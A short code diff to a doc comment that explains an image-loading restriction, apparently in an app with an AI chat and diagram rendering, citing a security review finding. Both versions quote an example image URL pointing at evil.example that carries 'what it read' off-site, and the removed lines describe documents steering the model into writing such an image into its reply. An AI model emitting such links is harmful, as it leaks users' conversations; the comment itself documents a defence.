@@ -3,13 +3,11 @@ import { cssFetchesOutside } from '../../utils/svgSanitize';
 /**
  * Which images a rendered document may load by itself.
  *
- * The AI chat renders what the model wrote, and the model writes what the
- * documents it read told it to. An image loads with no click, so
- * `![](https://evil.example/?q=<what it read>)` in a reply used to send the
- * conversation off-site without anyone approving anything
- * (security-review-2026-10-06.md SR-6). In the chat an image therefore loads
- * only from this origin, `data:` or `blob:`; anything else becomes a link the
- * reader can choose to open.
+ * A diagram's SVG goes into the app's own DOM, and an image loads with no
+ * click. A diagram that names `https://evil.example/?q=<what it read>` would
+ * send that off-site without anyone approving anything
+ * (security-review-2026-10-06.md SR-6). Only this origin, `data:` or `blob:`
+ * gets through.
  */
 
 /**
